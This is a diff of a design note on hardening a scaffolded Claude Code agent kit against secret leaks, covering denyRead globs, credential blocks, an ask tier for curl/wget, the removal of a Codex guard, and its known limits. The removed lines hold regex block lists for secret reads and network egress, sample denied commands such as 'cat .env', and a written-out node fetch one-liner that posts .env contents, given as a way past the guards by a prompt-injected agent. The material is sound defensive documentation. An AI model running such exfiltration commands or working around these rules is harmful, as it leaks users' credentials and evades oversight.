@@ -6,7 +6,7 @@ layer: scaffold
 status: active
 lang: en
 related: [features/beaver-kit/beaver-kit.spec.en.md]
-keywords: [securityhardening, denyread, sensitivefilepatterns, secretreadguard, networkegress, auditlog, gitignore, failclosed, envfiles, credentialspatterns]
+keywords: [securityhardening, denyread, credentialspatterns, networkegress, auditlog, gitignore, envfiles, knownlimits]
 updated: 2026-11-29
 ---
 
@@ -14,13 +14,15 @@ updated: 2026-11-29
 
 ## Context
 
-Scaffolded beaver projects and this repo's dogfooded Beaver Kit originally leaked environment secrets through multiple channels: generated `.gitignore` templates did not exclude `.env` files, Claude's `sandbox.filesystem.denyRead` globs were narrow, Codex had no secret-read or network-egress protection at all, and guard denials went unlogged. These gaps create accident-prone defaults where secrets can be committed, read by agents, or exfiltrated without detection.
+Scaffolded beaver projects and this repo's dogfooded Beaver Kit originally leaked environment secrets through multiple channels: generated `.gitignore` templates did not exclude `.env` files, Claude's `sandbox.filesystem.denyRead` globs were narrow, and guard denials went unlogged. These gaps create accident-prone defaults where secrets can be committed or read by agents.
+
+Since 3.0.0 the kit targets Claude Code only. The Codex guard that once added command-level protections was removed with Codex support (plan: `.beaver/plans/remove-codex/00-overview.md`). The protections below are the ones the Claude-only kit ships today, and the gaps against the removed guard are recorded under "Known limits".
 
 ## Root Cause / Key Finding
 
-The scaffold templates treated secret-file protection as afterthought configuration rather than a first-class default. Environment variables (`.env`, `.env.local`, `.env.*.local`) were never explicitly ignored in generated projects, relying on developer memory to add them post-scaffold. Claude's file-read sandbox was narrowly scoped (`.env` only), Codex had no equivalent guard, and the two providers could not share sensitive-path definitions — leaving them free to drift.
+The scaffold templates treated secret-file protection as afterthought configuration rather than a first-class default. Environment variables (`.env`, `.env.local`, `.env.*.local`) were never explicitly ignored in generated projects, relying on developer memory to add them post-scaffold. Claude's file-read sandbox was narrowly scoped (`.env` only).
 
-Additionally, guard decisions (write-scope ACL denials, secret-read denials, network-egress denials) happened silently — no audit trail meant denials could only be discovered through interactive testing or failure reproduction, not visibility into what was actually blocked.
+Additionally, guard decisions (write-scope ACL denials) happened silently — no audit trail meant denials could only be discovered through interactive testing or failure reproduction, not visibility into what was actually blocked.
 
 ## Solution / Pattern
 
@@ -40,26 +42,13 @@ This ensures:
 - `.env` files are never accidentally committed (and resurfaced in history via git reflog).
 - `.env.example` is trackable for team sharing of required keys.
 - `.agents/audit.log` (the guard audit trail, see below) remains local-only and untracked.
-- The same template is shared by all scaffolable project types (react-vite, chrome-extension) — one source, both emit identically.
+- The react-vite and chrome-extension scaffolds emit the same `gitignoreTemplate()` from `src/scaffold/react-vite/templates/gitignore.ts`.
 
 ### Claude: Expanded sandbox.filesystem.denyRead
 
-Claude's sandboxed file-read protection is configured via `sandbox.filesystem.denyRead` in `.claude/settings.json` (both scaffolded and dogfood instances). The 8-entry deny list is derived from a single source, `SENSITIVE_FILE_PATTERNS`, in `src/scaffold/shared/kit-setup.ts`:
+Claude's sandboxed file-read protection is configured via `sandbox.filesystem.denyRead` in `.claude/settings.json` (both scaffolded and dogfood instances). The 8-entry deny list is written directly in `kit-assets/.claude/settings.json`, the asset that both the dogfood regen and `buildKitFileMap()` read. No TypeScript constant holds it.
 
-```javascript
-const SENSITIVE_FILE_PATTERNS = [
-  "**/.env",
-  "**/.env.*",
-  "**/*.pem",
-  "**/*.key",
-  "**/credentials*",
-  "**/secrets*",
-  "~/.ssh/**",
-  "~/.aws/**"
-];
-```
-
-**In `.claude/settings.json`:**
+**In `kit-assets/.claude/settings.json`:**
 ```json
 {
   "sandbox": {
@@ -79,25 +68,27 @@ const SENSITIVE_FILE_PATTERNS = [
 }
 ```
 
-These globs block Claude from reading:
+These globs are meant to block Claude from reading:
 - `.env` and variant files (environment configuration)
 - `.pem` and `.key` files (TLS/SSH keys)
 - Files named `credentials*` or `secrets*` (generic secret holders)
 - System credential stores at `~/.ssh/` and `~/.aws/` (home-directory keys and config)
 
-The `~/` prefix is [officially supported](https://code.claude.com/docs/en/sandboxing) by Claude Code's sandbox glob matcher and expands to the user's home directory at enforcement time.
+The asset never sets `sandbox.enabled`. Whether `denyRead` is enforced without it, and on native Windows, is **unverified** (see Known limits).
+
+The `~/` prefix is [officially supported](https://code.claude.com/docs/en/sandboxing) by Claude Code's sandbox glob matcher and expands to the user's home directory at enforcement time (from earlier research, not re-verified).
 
 ### Claude: sandbox.credentials (dedicated credential protection)
 
-Claude Code v2.1.187+ supports a `credentials` block (alongside `denyRead`) for stronger, more targeted credential protection. While `denyRead` globs alone only block file reads, `credentials` entries with `mode: "deny"` both deny the file read AND automatically unset named environment variables before every sandboxed Bash command executes.
+Claude Code v2.1.187+ supports a `credentials` block (alongside `denyRead`) for stronger, more targeted credential protection (from earlier research, not re-verified). While `denyRead` globs alone only block file reads, `credentials` entries with `mode: "deny"` both deny the file read AND automatically unset named environment variables before every sandboxed Bash command executes (from earlier research, not re-verified).
 
 **Why this matters:** A credential sitting in the process environment (e.g., `AWS_SECRET_ACCESS_KEY` injected by a developer's shell rc file) can still be leaked by agents even if the file is blocked by `denyRead`. The `credentials` block closes this gap — it unsets the variable so accidental reads or exfiltration attempts via the environment fail predictably.
 
-**In `.claude/settings.json` (both scaffolded and dogfood instances):**
+**In `kit-assets/.claude/settings.json`:**
 ```json
 {
   "sandbox": {
-    "filesystem": { "denyRead": [ /* 8 existing globs */ ] },
+    "filesystem": { "denyRead": [ /* 8 globs, listed above */ ] },
     "credentials": {
       "files": [
         { "path": "~/.aws/credentials", "mode": "deny" },
@@ -119,37 +110,23 @@ Claude Code v2.1.187+ supports a `credentials` block (alongside `denyRead`) for 
 - `denyRead` stays in place as defense-in-depth for a broader glob set (`.pem`, `.key`, `credentials*`, `secrets*`, etc.). It blocks any file matching those patterns, regardless of whether the `credentials` block knows about it.
 - `credentials` explicitly lists files and environment variables that pose the highest risk, combining both file-read denial and variable unset into one targeted block.
 
-**Mode options:** File entries only support `mode: "deny"` (environment variables also accept `mode: "mask"` — substitutes a per-session sentinel so tools like `gh`/`npm` keep working — but mask is only honored in user/managed settings, not project-level `.claude/settings.json` or `.claude/settings.local.json`). We use `"deny"` here for clarity: the credential is not available, period.
+**Mode options:** File entries only support `mode: "deny"` (environment variables also accept `mode: "mask"` — substitutes a per-session sentinel so tools like `gh`/`npm` keep working — but mask is only honored in user/managed settings, not project-level `.claude/settings.json` or `.claude/settings.local.json`). We use `"deny"` here for clarity: the credential is not available, period. (From earlier research, not re-verified.)
 
-**Single source of truth:** Because `kit-assets/.claude/settings.json` is the asset read by both the dogfood regen script and `buildKitFileMap()` (which generates scaffolded projects), editing the asset once keeps both kit instances in sync automatically — the same single-source-of-truth pattern already applied to `SENSITIVE_FILE_PATTERNS` and the gitignore template.
+**Single source of truth:** `kit-assets/.claude/settings.json` is the asset read by both the dogfood regen script and `buildKitFileMap()` (which generates scaffolded projects), so editing the asset once keeps both kit instances in sync automatically, the same way the gitignore template is shared. The asset has one token, `{{scriptsDir}}`, in the UserPromptSubmit hook command; the deny, ask and sandbox lists have no token and are identical in every render.
 
-### Codex: Shared SECRET_READ_PATTERNS Guard
+### Claude: Command Rules (permissions.deny and permissions.ask)
 
-Codex lacks a native sandbox, so secret-read protection is enforced by a guard script hook (`codex-permission-guard.mjs`). To prevent the Claude and Codex secret-file lists from drifting independently, both providers derive their patterns from the same `SENSITIVE_FILE_PATTERNS` source via a helper function in `src/scaffold/shared/kit-setup.ts`, `buildCodexSecretFileTargetSource()`, which converts glob syntax (e.g., `**/.env`, `~/.aws/**`) to regex metacharacter-escaped fragments (e.g., `\.env`, `\.aws/`).
+`kit-assets/.claude/settings.json` also sets `permissions`:
 
-**Codex SECRET_READ_PATTERNS group** (in `.codex/scripts/codex-permission-guard.mjs` and its scaffold-template twin):
+- `permissions.deny` (`Bash(...)` rules, the git commands a human must run): `git push`, `git commit`, `git merge`, `git rebase`, `git tag`, `git branch -D`, `git branch -d`, `git reset --hard`, `git clean`.
+- `permissions.ask`: `Bash(curl*)`, `Bash(wget*)`, `Bash(Invoke-WebRequest*)`.
 
-```javascript
-const SECRET_READ_PATTERNS = [
-  // Derived from SENSITIVE_FILE_PATTERNS; matches commands that read secret files
-  /\b(?:cat|less|head|tail|grep|sed|awk|strings)\s+[^\s]*(?:\.env|\.env\.|\.pem|\.key|credentials|secrets|\.ssh|\.aws)/,
-  // Bare environment dump (no arguments)
-  /^\s*(?:printenv|env)\s*$/
-];
-```
+No `Read(...)` deny rule exists, and no rule names the PowerShell tool.
 
-The guard denies any command matching `SECRET_READ_PATTERNS` at the regex-match level (**fail-closed**), preventing:
-- Text-file readers (`cat`, `less`, `head`, `tail`) with sensitive-file arguments
-- Grep/sed/awk/strings on secret files
-- Bare `printenv` or `env` (which dumps the entire environment, potentially including injected secrets)
+### Network Egress: permissions.ask (Claude)
 
-**Fail-closed design:** A match unconditionally denies, favoring false positives (agent must ask user to run one command manually) over false negatives (silent secret leak). The rationale: false positives are reversible and discoverable; false negatives are not.
+Network commands (`curl`, `wget`, `Invoke-WebRequest`) can silently send file contents or environment variables to external hosts. The Claude side uses an ask tier:
 
-### Network Egress: ask (Claude) vs. deny (Codex)
-
-Network commands (`curl`, `wget`, `Invoke-WebRequest`) can silently exfiltrate file contents or environment variables to external hosts without user awareness.
-
-**Claude: `permissions.ask` tier** (in `.claude/settings.json`):
 ```json
 {
   "permissions": {
@@ -162,41 +139,38 @@ Network commands (`curl`, `wget`, `Invoke-WebRequest`) can silently exfiltrate f
 }
 ```
 
-When an agent issues a network command, Claude Code prompts the user for approval before execution. The user can review the command and its arguments before approving, denying, or canceling.
-
-**Codex: NETWORK_EGRESS_PATTERNS deny** (in `.codex/scripts/codex-permission-guard.mjs`):
-
-Codex has no interactive "ask" tier in its hook protocol, so network commands are unconditionally denied via a third pattern group:
-
-```javascript
-const NETWORK_EGRESS_PATTERNS = [
-  /\b(?:curl|wget)\b/,
-  /\bInvoke-WebRequest\b/
-];
-```
-
-**Claude/Codex Asymmetry (Documented):** Claude users see an approval prompt and can override it; Codex agents cannot make network calls at all (stricter, but safe). This is a deliberate trade-off — the absence of an interactive "ask" hook in Codex means we default to the safer (deny) fallback rather than silently proceeding.
+When an agent issues a network command, Claude Code prompts the user for approval before execution. The user can review the command and its arguments before approving, denying, or canceling. This is a prompt, not a denial.
 
 ### Guard Audit Log: .agents/audit.log
 
-All guard-mediated denials append one line to `.agents/audit.log` (gitignored, local-only):
+Each write-scope denial by the Claude guard `.claude/scripts/agent-guard.mjs` appends one line to `.agents/audit.log` (gitignored, local-only):
 
 ```
-2026-07-04T14:32:18.045Z | planner | deny | agent 'planner' attempted write to 'src/index.ts' (outside writeScope 'plans/')
-2026-07-04T14:32:25.123Z | unknown | deny | command attempted secret-file read: cat .env
-2026-07-04T14:32:31.456Z | unknown | deny | network egress denied: curl https://external.com/upload
+<ISO 8601 timestamp> | <agent_type or "unknown"> | deny | <reason, truncated to 150 chars>
 ```
 
-**Format:** `<ISO 8601 timestamp> | <agent_type or "unknown"> | deny | <reason, truncated to 150 chars>`
+The log is written by `audit-log.mjs` (kit scripts directory), which the guard calls. The helper creates `.agents/` on first write and wraps all file I/O in try/catch, so a logging failure never breaks the guard.
 
-The audit log is populated by a standalone `scripts/audit-log.mjs` helper wired into three deny call sites:
-1. `.claude/scripts/agent-guard.mjs` (write-scope ACL denials) — logs with `agent_type` from the hook payload
-2. `.codex/scripts/agent-guard-codex.mjs` (write-scope ACL denials) — logs with `agent_type` from the SubagentStart temp file
-3. `.codex/scripts/codex-permission-guard.mjs` (secret-read, network-egress, git denials) — logs with `agent_type: 'unknown'` (Codex PreToolUse payloads carry no agent identity)
+**Hard Limitation:** Claude's native `permissions.deny` and `permissions.ask` rules and its `sandbox` denials are enforced inside Claude Code itself, with no hook firing. These denials are **never logged**. Only write-scope denials from the guard reach the audit log. This is a documented limitation, not a bug.
 
-The helper creates `.agents/` on first write (via `mkdirSync(..., { recursive: true })`) and wraps all file I/O in try/catch so logging failures never break the guard itself.
+## Known limits
 
-**Hard Limitation:** Claude's native `permissions.deny` (static lists in settings.json) and `sandbox.filesystem.denyRead` (file sandbox) are enforced inside Claude Code itself with no hook firing — these denials are **never logged**. Only guard-script-mediated denials (write-scope ACL, codex-permission-guard.mjs patterns) appear in the audit log. This is a documented limitation, not a bug.
+The Codex guard (`codex-permission-guard.mjs`) ran only in Codex sessions, so Claude sessions never had its protections, and removing Codex removes nothing a Claude user had. The table compares what the removed guard covered with what the Claude side covers now. It is a record of gaps, not a claim that the Claude side equals the removed guard.
+
+| Removed Codex guard covered | Claude side now | Status |
+|---|---|---|
+| git push, commit, merge, rebase, tag, branch -D/-d, reset --hard, clean | the same list in `permissions.deny` as `Bash(...)` rules | Same list. No rule names the PowerShell tool. |
+| `cat`/`grep` and similar reads of `.env`, `*.pem`, `*.key`, credentials, secrets, `.ssh`, `.aws` | `sandbox.filesystem.denyRead`, the same 8 patterns | Weaker or unverified. `sandbox.enabled` is never set, and there is no `Read(...)` deny rule. |
+| bare `env` / `printenv` denied | five environment variables in `sandbox.credentials` | Weaker. No command rule; only the five named variables are covered. |
+| `curl` / `wget` / `Invoke-WebRequest` denied | `permissions.ask` | Weaker. The user is prompted; the command is not denied. |
+| each denial written to `.agents/audit.log` | native denials never reach the log | Weaker. Only write-scope denials are logged. |
+| write scope (`agent-guard-codex.mjs`) | `.claude/scripts/agent-guard.mjs`, same core | Equal. |
+
+**Unverified:** `denyRead` without `sandbox.enabled`. The asset never sets `sandbox.enabled`. Whether `denyRead` takes effect without it, and on native Windows, has not been checked against the current Claude Code docs.
+
+**Lost for everyone:** the nine executable Codex guard tests and the unknown-audit-line test went with the Codex guard. No test now executes a command-level denial, so the rules above are not exercised by the test suite.
+
+**Tracking:** the Claude-side gap is not fixed by the Codex removal. Plan `.beaver/plans/remove-codex/04-version-and-close.md` covers filing it as a backlog item.
 
 ## Key Decisions
 
@@ -204,35 +178,25 @@ The helper creates `.agents/` on first write (via `mkdirSync(..., { recursive: t
 
 **These measures are accident-prevention and defense-in-depth, NOT a security boundary.**
 
-- **Not sandboxing.** A regex-matched deny on `cat .env` can be bypassed by reading the file through an alternative binary (`xxd`, `od`, `strings` on memory) or `node -e "require('fs').readFileSync('.env')"` or piping through a variable. The guards heuristically block the most common accidental reads, not all possible reads.
-- **Not anti-exfiltration.** An adversarial or prompt-injected agent can still exfiltrate secrets via unguarded binaries (e.g., `node -e "fetch(url, {method: 'POST', body: require('fs').readFileSync('.env')})"`) or by encoding output as part of normal task completion. The network-egress patterns block `curl`/`wget` directly, not all possible network I/O.
-- **Not unbypassable.** A fully compromised or adversarially-prompted agent can enumerate the guards and work around them. The real security boundary lives at the OS and sandbox level, not in our regex heuristics.
+- **Not sandboxing.** Command rules match Bash command text. A different command or binary can reach the same file or host. Bash file operations are not scope-checked by the write guard (see beaver-kit, "Hard boundary ⇔ no Bash").
+- **Not anti-exfiltration.** A prompt-injected agent can still send data through a tool or command that no rule covers.
+- **Not unbypassable.** A compromised or adversarially-prompted agent can work around the rules. The real security boundary lives at the OS and sandbox level, not in these settings.
 
-**The actual value:** These guards catch the common accidental cases — a distracted developer, a prompt that naively tries `cat .env`, an agent that defaults to `curl` for a network call — without blocking normal development. They are one layer of defense-in-depth, not the only layer.
+**The actual value:** These measures catch the common accidental cases — a distracted developer, a prompt that naively reads `.env`, an agent that defaults to `curl` — without blocking normal development. They are one layer of defense-in-depth, not the only layer.
 
-### Single Source of Truth: SENSITIVE_FILE_PATTERNS
+### Single Source of Truth: kit-assets/.claude/settings.json
 
-To prevent the Claude and Codex secret-file lists from drifting, both are derived from `SENSITIVE_FILE_PATTERNS`, a TS-level array in `src/scaffold/shared/kit-setup.ts`. This is the single source of truth; changes to sensitive-path coverage must edit this one array. For Claude, the `denyRead` glob list is embedded directly in `kit-assets/.claude/settings.json` (the asset file read at build time). For Codex, `buildCodexSecretFileTargetSource()` automatically generates matching regex fragments, so both providers stay in sync when `SENSITIVE_FILE_PATTERNS` changes.
-
-**Why this matters:** If `.claude/settings.json` and `.codex/scripts/codex-permission-guard.mjs` were edited separately, they would inevitably drift over time — one would add `.pem` files and the other wouldn't, or one would forget `~/.aws/` — leaving blind spots in the less-frequently-reviewed provider's files.
-
-### Fail-Closed vs. Fail-Open
-
-- **Secret-read (`SECRET_READ_PATTERNS`):** Fail-closed at the pattern-matching level. Any command matching a secret-read pattern is unconditionally denied. The JSON-parse failure path (if Codex's hook payload is malformed) is fail-open, but this is a non-path in practice — the hook invocation is internal to Codex, not user-supplied JSON. Rationale: false positives (agent must ask user to run a read manually) are far less costly than false negatives (silent secret leak).
-- **Network egress (`NETWORK_EGRESS_PATTERNS`):** Codex denies on match (fail-closed); Claude prompts (ask tier, user override). Rationale: same as secret-read — safer to block and ask the user than to silently allow.
-- **Git commands (`DENY_PATTERNS`):** Fail-open on JSON parse (unchanged from prior design). Rationale: the git-command guard is legacy and narrow (only blocks direct `git push`, not all git operations); the parse-error fallback is accept-and-proceed to avoid false blocks on malformed payloads.
-
-The split fail-modes (fail-closed for secret/network, fail-open for git on parse error) is intentional: the guards are ordered (git, then secret, then network), so a command matching secret or network still gets a deny reason even if later logic fails.
+The sensitive-file list and the command rules are written in one asset, `kit-assets/.claude/settings.json`. It is rendered into both the dogfood `.claude/settings.json` and every scaffolded kit. The file has one token, `{{scriptsDir}}`, in the UserPromptSubmit hook command; its deny, ask and sandbox lists have no token and are identical in every render. Changes to sensitive-path coverage edit that file.
 
 ### Gitignore: Shared Template, Scope
 
-Both react-vite and chrome-extension scaffolds use the same `gitignoreTemplate()` from `src/scaffold/react-vite/templates/gitignore.ts`, so `.env` and audit-log exclusions are automatically applied to both. Future project types that re-use the same template also inherit this behavior with no additional edits.
+The react-vite and chrome-extension scaffolds use the same `gitignoreTemplate()` from `src/scaffold/react-vite/templates/gitignore.ts`, so `.env` and audit-log exclusions apply to both. The backend scaffold has its own `.gitignore` template.
 
 The template itself is static (no cart-conditional sections), keeping it maintenance-free: environment variables should be ignored unconditionally, regardless of project configuration.
 
 ### Audit Log Rotation and Retention
 
-The audit log (`scripts/audit-log.mjs`) appends indefinitely — no rotation, no cleanup, no configurability. This is an accepted trade-off:
+The audit log (`audit-log.mjs`) appends indefinitely — no rotation, no cleanup, no configurability. This is an accepted trade-off:
 - **Pro:** Simplicity; long-lived projects accumulate a diagnostic trail without explicit management.
 - **Con:** The log grows unbounded; projects with many guard denials will accumulate noise.
 
@@ -240,12 +204,11 @@ Rotation and retention are speculative requirements (not in the original plan) a
 
 ## Related Files
 
-- `kit-assets/.claude/settings.json` — Single source-of-truth asset (read by both dogfood regen and scaffolded projects via `readAsset()`)
-- `src/scaffold/shared/kit-setup.ts` — `SENSITIVE_FILE_PATTERNS` single source, `buildCodexSecretFileTargetSource()`, `readAsset()` asset loader
+- `kit-assets/.claude/settings.json` — single source-of-truth asset (read by both dogfood regen and scaffolded projects via `readAsset()`)
+- `kit-assets/.claude/scripts/agent-guard.mjs` — Claude write-scope ACL guard (calls `appendAuditLog`); dogfood copy at `.claude/scripts/agent-guard.mjs`
+- `kit-assets/scripts/audit-log.mjs` — audit-log helper imported by the Claude guard
+- `kit-assets/scripts/agent-guard-core.mjs` — shared ACL logic imported by the Claude guard
+- `src/scaffold/shared/kit-setup.ts` — `buildKitFileMap()` and the `readAsset()` asset loader
 - `src/scaffold/react-vite/templates/gitignore.ts` — `.gitignore` template (shared by react-vite and chrome-extension)
-- `.claude/settings.json` — Dogfood Claude provider config (regenerated via `regen-dogfood.ts` from `kit-assets/.claude/settings.json`)
-- `.codex/scripts/codex-permission-guard.mjs` — Dogfood Codex guard (mirrors scaffold template, same pattern groups)
-- `scripts/audit-log.mjs` — Shared audit-log helper (imported by both Claude and Codex guard adapters)
-- `.claude/scripts/agent-guard.mjs` — Claude write-scope ACL guard (calls `appendAuditLog`)
-- `.codex/scripts/agent-guard-codex.mjs` — Codex write-scope ACL guard (calls `appendAuditLog`)
-- `plans/security-hardening/` — Implementation phases (01 scaffold-gitignore, 02 claude-denyread, 03 shared-secret-guard, 04 network-egress, 05 audit-log)
+- `.claude/settings.json` — dogfood Claude provider config (regenerated via `regen-dogfood.ts` from `kit-assets/.claude/settings.json`)
+- `.beaver/plans/.archive/security-hardening/` — archived implementation plan (01 scaffold-gitignore, 02 claude-denyread, 03 shared-secret-guard, 04 network-egress, 05 audit-log; also 00-overview and 06-docs-spec-handoff)
